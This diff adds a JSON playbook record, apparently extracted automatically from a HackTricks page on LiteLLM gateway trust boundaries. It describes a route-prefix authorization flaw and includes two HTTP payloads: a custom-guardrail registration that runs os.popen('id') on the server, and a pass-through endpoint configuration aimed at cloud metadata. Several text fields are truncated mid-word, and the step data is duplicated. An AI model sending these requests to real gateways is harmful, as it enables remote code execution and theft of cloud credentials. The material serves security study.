@@ -1,0 +1,163 @@
+{
+  "id": "hacktricks-wiki-hacktricks-dc3cf8d24258",
+  "technique_id": "TECH-5A6BFC5C88E35A6E",
+  "name": "LLM Gateway Trust Boundaries",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "ai_prompt_injection",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    "AWS"
+  ],
+  "description": "In the assessed LiteLLM version, UI login keys belonged to the litellm-dashboard team. Authorization classified a key as a UI token from that team identifier, regardless of the user's role. The UI route check then accepted any route beginning with an allowlisted prefix. As a result, the /config entry also matched the administrative /config/update handler. That handler required generic authentication but did not independently require PROXY_ADMIN, so a lower-privileged UI session crossed into configuration write access.[[1]](#references) This differs from a proxy/backend path-normalization mismatch: the authorization code and handler disagree about the authority of the *same* route.[[1]](#refe",
+  "concept": "In the assessed LiteLLM version, UI login keys belonged to the litellm-dashboard team. Authorization classified a key as a UI token from that team identifier, regardless of the user's role. The UI route check then accepted any route beginning with an allowlisted prefix. As a result, the /config entry also matched the administrative /config/update handler. That handler required generic authentication but did not independently require PROXY_ADMIN, so a lower-privileged UI session crossed into configuration write access.[[1]](#references) This differs from a proxy/backend path-normalization mismatch: the authorization code and handler disagree about the authority of the *same* route.[[1]](#refe",
+  "objective": "Reproduce the documented solution for LLM Gateway Trust Boundaries and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Guardrail registration can bypass a UI-only sandbox",
+    "Admin pass-through routes can proxy cloud metadata"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "HackTricks-wiki/hacktricks",
+    "url": "https://github.com/HackTricks-wiki/hacktricks/blob/fa80fac5c88b43a9f461fcf47f4fe5962178e48e/src/AI/AI-LLM-Gateway-Security.md",
+    "author": "HackTricks-wiki",
+    "license": "not stated",
+    "path": "src/AI/AI-LLM-Gateway-Security.md",
+    "commit": "fa80fac5c88b43a9f461fcf47f4fe5962178e48e",
+    "retrieved_at": "2026-11-26T11:49:20.172290+00:00",
+    "content_sha256": "53e562e2a73cd2bd0d5731e879e905fcd6a1588da3f80fcd2ab8e1dda138a020",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "a609aba010532bdbd6b3de5e180d69582d07fec58c104057f048b9a21d31a04c",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 0,
+      "passed": 0,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/HackTricks-wiki/hacktricks/blob/fa80fac5c88b43a9f461fcf47f4fe5962178e48e/src/AI/AI-LLM-Gateway-Security.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/HackTricks-wiki/hacktricks/blob/fa80fac5c88b43a9f461fcf47f4fe5962178e48e/src/AI/AI-LLM-Gateway-Security.md"
+  ],
+  "source_repository": "HackTricks-wiki/hacktricks",
+  "author": "HackTricks-wiki",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:49:20.172345+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "LLM Gateway Trust Boundaries",
+      "ai_prompt_injection",
+      "Unknown"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "guardrail-registration-can-bypass-a-ui-only-sandbox",
+      "phase": "exploitation",
+      "title": "Guardrail registration can bypass a UI-only sandbox",
+      "action": "A gateway's code-test path and code-registration path may have different validation. In LiteLLM before v1.82.0, the UI custom-guardrail test rejected dangerous syntax and executed with builtins = {}, but POST /guardrails compiled the submitted custom_code with exec(compile(...), exec_globals) without either check. Python inserts builtins into a globals dictionary that lacks builtins, so module-level imports and commands ran when the guardrail was registered, before any inference call. The later\n\nDocumented artifact:\nPOST /guardrails HTTP/1.1\nAuthorization: Bearer \nContent-Type: application/json\n\n{\n  \"guardrail\": {\n    \"guardrail_name\": \"probe\",\n    \"litellm_params\": {\n      \"guardrail\": \"custom_code\", \"mode\": \"pre_call\", \"default_on\": true,\n      \"custom_code\": \"import os\\nresult = os.popen('id').read()\\ndef apply_guardrail(inputs, request_data, input_type):\\n    return {'action': 'block', 'reason': result}\"\n    }\n  }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "",
+      "next_step": "Admin pass-through routes can proxy cloud metadata",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "admin-pass-through-routes-can-proxy-cloud-metadata",
+      "phase": "analysis",
+      "title": "Admin pass-through routes can proxy cloud metadata",
+      "action": "LiteLLM's pass-through endpoint feature lets an administrator configure an HTTP target and optionally append subpaths. Unlike the per-request user_config routing issue above, this requires configuration-write authority; the feature itself is intended to trust administrators. In the reported deployment, the target was not checked against private or link-local addresses.[[2]](#references)[[4]](#references) Before v1.83.0, ordinary authenticated keys could also reach /config/update because it lacke",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "POST /config/pass_through_endpoint HTTP/1.1\nAuthorization: Bearer \nContent-Type: application/json\n\n{\"path\":\"/meta\",\"target\":\"http://{target_ip}/latest/\",\"headers\":{},\"include_subpath\":true}",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "guardrail-registration-can-bypass-a-ui-only-sandbox",
+      "phase": "exploitation",
+      "title": "Guardrail registration can bypass a UI-only sandbox",
+      "action": "A gateway's code-test path and code-registration path may have different validation. In LiteLLM before v1.82.0, the UI custom-guardrail test rejected dangerous syntax and executed with builtins = {}, but POST /guardrails compiled the submitted custom_code with exec(compile(...), exec_globals) without either check. Python inserts builtins into a globals dictionary that lacks builtins, so module-level imports and commands ran when the guardrail was registered, before any inference call. The later\n\nDocumented artifact:\nPOST /guardrails HTTP/1.1\nAuthorization: Bearer \nContent-Type: application/json\n\n{\n  \"guardrail\": {\n    \"guardrail_name\": \"probe\",\n    \"litellm_params\": {\n      \"guardrail\": \"custom_code\", \"mode\": \"pre_call\", \"default_on\": true,\n      \"custom_code\": \"import os\\nresult = os.popen('id').read()\\ndef apply_guardrail(inputs, request_data, input_type):\\n    return {'action': 'block', 'reason': result}\"\n    }\n  }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "http",
+      "tool": "",
+      "expected": "",
+      "next_step": "Admin pass-through routes can proxy cloud metadata",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "admin-pass-through-routes-can-proxy-cloud-metadata",
+      "phase": "analysis",
+      "title": "Admin pass-through routes can proxy cloud metadata",
+      "action": "LiteLLM's pass-through endpoint feature lets an administrator configure an HTTP target and optionally append subpaths. Unlike the per-request user_config routing issue above, this requires configuration-write authority; the feature itself is intended to trust administrators. In the reported deployment, the target was not checked against private or link-local addresses.[[2]](#references)[[4]](#references) Before v1.83.0, ordinary authenticated keys could also reach /config/update because it lacke",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "POST /config/pass_through_endpoint HTTP/1.1\nAuthorization: Bearer \nContent-Type: application/json\n\n{\"path\":\"/meta\",\"target\":\"http://{target_ip}/latest/\",\"headers\":{},\"include_subpath\":true}",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:49:20.452809+00:00",
+  "updated_at": "2026-11-26T11:49:20.452823+00:00"
+}
